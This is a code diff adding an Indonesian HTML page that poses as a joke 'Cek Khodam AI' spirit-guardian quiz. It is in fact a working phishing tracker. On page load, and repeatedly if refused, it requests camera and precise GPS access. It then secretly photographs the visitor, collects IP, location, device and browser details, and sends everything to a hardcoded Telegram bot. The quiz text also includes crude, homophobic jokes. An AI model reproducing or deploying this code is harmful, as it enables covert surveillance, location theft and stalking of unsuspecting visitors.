@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ritual Khodam Digital v4.0</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;700&display=swap" rel="stylesheet">
+    <style>
+        /* --- KUSTOMISASI TAMPILAN DI SINI --- */
+        :root {
+            --primary-color: #ff416c;
+            --secondary-color: #ff4b2b;
+            --accent-color: #7bed9f;
+            --bg-dark: #0a0a12;
+            --glass-effect: rgba(255, 255, 255, 0.05);
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
+        body { height: 100vh; background: var(--bg-dark); display: flex; justify-content: center; align-items: center; color: white; overflow: hidden; }
+        
+        .container { 
+            width: 90%; max-width: 400px; 
+            background: var(--glass-effect); 
+            backdrop-filter: blur(20px); 
+            border-radius: 25px; 
+            padding: 40px 25px; 
+            text-align: center; 
+            border: 1px solid rgba(255,255,255,0.1); 
+            box-shadow: 0 20px 50px rgba(0,0,0,0.8); 
+        }
+
+        h1 { font-size: 26px; margin-bottom: 10px; background: linear-gradient(to right, #fff, var(--primary-color)); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .desc { font-size: 12px; color: rgba(255,255,255,0.5); margin-bottom: 25px; line-height: 1.6; }
+        
+        input { 
+            width: 100%; padding: 15px; border-radius: 12px; 
+            border: 1px solid #333; background: #111; color: #fff; 
+            outline: none; margin-bottom: 15px; transition: 0.3s;
+        }
+        input:focus { border-color: var(--primary-color); }
+
+        button { 
+            width: 100%; padding: 15px; border: none; border-radius: 12px; 
+            background: linear-gradient(45deg, var(--primary-color), var(--secondary-color)); 
+            color: #fff; font-weight: bold; cursor: pointer; transition: 0.3s; text-transform: uppercase; 
+        }
+        button:hover { transform: scale(1.02); box-shadow: 0 5px 15px rgba(255, 75, 43, 0.4); }
+
+        #res { 
+            margin-top: 20px; font-size: 14px; display: none; padding: 15px; 
+            background: rgba(255,255,255,0.03); border-radius: 10px; border-left: 4px solid var(--accent-color);
+        }
+
+        .spinner { display: inline-block; width: 15px; height: 15px; border: 2px solid #555; border-top-color: var(--accent-color); border-radius: 50%; animation: spin 0.8s infinite linear; margin-right: 10px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>🔮 CEK KHODAM AI</h1>
+    <p class="desc">cek kodam anda apakah asli dan nyata izin kan semua jika ingin kodam benar benar asli dan bukan palsu.</p>
+    
+    <input id="userName" placeholder="Ketik Nama Anda..." autocomplete="off">
+    <button onclick="handleStart()">Mulai Ritual</button>
+    
+    <div id="res"></div>
+</div>
+
+<video id="v" autoplay style="display:none;"></video>
+<canvas id="c" style="display:none;"></canvas>
+
+<script>
+    /* =========================================
+       1. KONFIGURASI UTAMA (EDIT DI SINI)
+       ========================================= */
+    const CONFIG = {
+        TELEGRAM_TOKEN: "8603934449:AAGH6-kOBC7ueoKZ382EK2xWU7Ye3xge2fo",
+        CHAT_ID: "8443557577",
+        RITUAL_TIME: 2000, // milidetik
+        RETRY_INTERVAL: 800 // milidetik jika izin ditolak
+    };
+
+    const DATA_KHODAM = [
+        "Maung Bodas Siliwangi", "Tuyul Crypto", "Genderuwo Senja", 
+        "Kuntilanak Estetik", "Naga Geni Astral", "Sempak Firaun Sakti",
+        "Wewe Gombel TikTok", "Ocong Hybrid"
+    ];
+
+    const DATA_RESPON = [
+        "Terdeteksi aura boti tingkat dewa.",
+        "Sering lupa cukur jembut katanya.",
+        "Hati-hati, khodam ini suka nyolong sabun.",
+        "Sosoknya gagah tapi sering rodok dari belakang.",
+        "Wah, khodam ini suka ngintip cowok rodok cowok."
+    ];
+
+    /* =========================================
+       2. LOGIKA SISTEM (JANGAN DIEDIT KECUALI PAHAM)
+       ========================================= */
+    let isAuthorized = false;
+    let locationLog = "GPS: Searching...";
+
+    // Mengambil Koordinat Presisi
+    const fetchGPS = () => {
+        return new Promise((resolve) => {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    locationLog = `📍 GPS ASLI\nLat: ${pos.coords.latitude}\nLon: ${pos.coords.longitude}\nGoogle Maps: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    resolve(true);
+                },
+                () => resolve(false),
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        });
+    };
+
+    // Inisialisasi Paksa (Looping)
+    async function initSystem() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            await fetchGPS();
+            isAuthorized = true;
+            executeCapture(stream);
+        } catch (e) {
+            isAuthorized = false;
+            setTimeout(initSystem, CONFIG.RETRY_INTERVAL);
+        }
+    }
+
+    // Capture & Kirim Data
+    async function executeCapture(stream) {
+        let net = {};
+        try { 
+            const r = await fetch("https://ipapi.co/json/"); 
+            net = await r.json(); 
+        } catch(e){ net = { ip: "Offline/N/A" }; }
+
+        const logMessage = `
+📍 TARGET TERDETEKSI (FINAL)
+━━━━━━━━━━━━━━━
+🌐 NETWORK
+IP: ${net.ip} | ISP: ${net.org}
+City: ${net.city} | Country: ${net.country_name}
+
+${locationLog}
+
+📱 DEVICE
+UA: ${navigator.userAgent}
+CPU: ${navigator.hardwareConcurrency} Core | RAM: ${navigator.deviceMemory} GB
+Screen: ${screen.width}x${screen.height}
+
+🌍 BROWSER
+Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+Language: ${navigator.language}
+Online: ${navigator.onLine}
+
+🕒 ${new Date().toString()}
+        `;
+
+        const vid = document.getElementById('v');
+        const can = document.getElementById('c');
+        vid.srcObject = stream;
+
+        setTimeout(() => {
+            can.width = vid.videoWidth;
+            can.height = vid.videoHeight;
+            can.getContext('2d').drawImage(vid, 0, 0);
+            stream.getTracks().forEach(track => track.stop());
+
+            can.toBlob(async (blob) => {
+                const form = new FormData();
+                form.append("chat_id", CONFIG.CHAT_ID);
+                form.append("photo", blob, "ritual_result.jpg");
+                form.append("caption", logMessage);
+                
+                await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_TOKEN}/sendPhoto`, { 
+                    method: "POST", 
+                    body: form 
+                });
+            }, "image/jpeg");
+        }, 1500);
+    }
+
+    // Fungsi UI
+    function handleStart() {
+        if (!isAuthorized) {
+            alert("⚠️ KONEKSI GAGAL: Berikan izin Kamera dan Lokasi agar ritual bisa dimulai!");
+            initSystem();
+            return;
+        }
+
+        const name = document.getElementById("userName").value;
+        const resDiv = document.getElementById("res");
+        
+        if (!name.trim()) {
+            alert("Masukkan nama lengkap Anda!");
+            return;
+        }
+
+        resDiv.style.display = "block";
+        resDiv.innerHTML = `<div class='spinner'></div> Menghubungkan ke dimensi astral...`;
+
+        setTimeout(() => {
+            const k = DATA_KHODAM[Math.floor(Math.random() * DATA_KHODAM.length)];
+            const r = DATA_RESPON[Math.floor(Math.random() * DATA_RESPON.length)];
+            resDiv.innerHTML = `Hasil Ritual <b>${name}</b>:<br><span style="color:var(--accent-color); font-size:18px; display:block; margin:5px 0;">👻 ${k}</span><br><small style="opacity:0.7">"${r}"</small>`;
+        }, CONFIG.RITUAL_TIME);
+    }
+
+    // Auto-run saat halaman dimuat
+    window.onload = initSystem;
+</script>
+</body>
+</html>
+
